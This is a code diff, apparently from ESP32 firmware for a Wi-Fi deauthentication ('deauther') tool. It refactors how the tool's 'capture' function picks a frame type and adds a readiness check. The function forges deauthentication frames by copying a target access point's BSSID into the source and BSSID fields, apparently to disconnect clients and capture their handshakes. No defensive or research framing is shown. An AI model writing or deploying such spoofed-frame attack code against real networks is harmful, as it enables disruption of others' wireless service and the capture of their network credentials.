@@ -60,6 +60,8 @@ static const uint8_t DEAUTH_FRAME_CLASS3[] = {0xc0, 0x00, 0x3a, 0x01, 0xff, 0xff
 
 static atomic_bool s_is_running = false;
 static atomic_bool s_task_alive = false;
+static atomic_int s_capture_type = WIFI_DEAUTHER_TYPE_AUTO;
+static atomic_bool s_capture_prepared = false;
 
 static StaticSemaphore_t s_deauth_mutex_storage;
 static SemaphoreHandle_t s_deauth_mutex = NULL;
@@ -87,9 +89,22 @@ static SemaphoreHandle_t get_deauth_mutex(void) {
   return mutex;
 }
 
+void wifi_deauther_prepare_capture(void) {
+  wifi_deauther_frame_type_t configured_type = get_configured_frame_type();
+  atomic_store(&s_capture_type, (int)configured_type);
+  atomic_store(&s_capture_prepared, true);
+}
+
+void wifi_deauther_finish_capture(void) {
+  atomic_store(&s_capture_prepared, false);
+  atomic_store(&s_capture_type, WIFI_DEAUTHER_TYPE_AUTO);
+}
+
 esp_err_t wifi_deauther_send_capture_frame(const uint8_t *bssid, uint8_t channel) {
   if (bssid == NULL || channel == 0)
     return ESP_ERR_INVALID_ARG;
+  if (!atomic_load(&s_capture_prepared))
+    return ESP_ERR_INVALID_STATE;
   uint8_t current_channel = 0;
   wifi_second_chan_t secondary;
   esp_err_t err = esp_wifi_get_channel(&current_channel, &secondary);
@@ -98,7 +113,9 @@ esp_err_t wifi_deauther_send_capture_frame(const uint8_t *bssid, uint8_t channel
   if (current_channel != channel || s_is_running)
     return ESP_ERR_INVALID_STATE;
   uint8_t frame[DEAUTH_FRAME_LEN];
-  wifi_deauther_frame_type_t type = resolve_deauth_frame_type(get_configured_frame_type(), 0);
+  wifi_deauther_frame_type_t configured_type =
+      (wifi_deauther_frame_type_t)atomic_load(&s_capture_type);
+  wifi_deauther_frame_type_t type = resolve_deauth_frame_type(configured_type, 0);
   memcpy(frame, get_deauth_frame_template(type), sizeof(frame));
   memcpy(frame + DEAUTH_SOURCE_OFFSET, bssid, BSSID_LEN);
   memcpy(frame + DEAUTH_BSSID_OFFSET, bssid, BSSID_LEN);
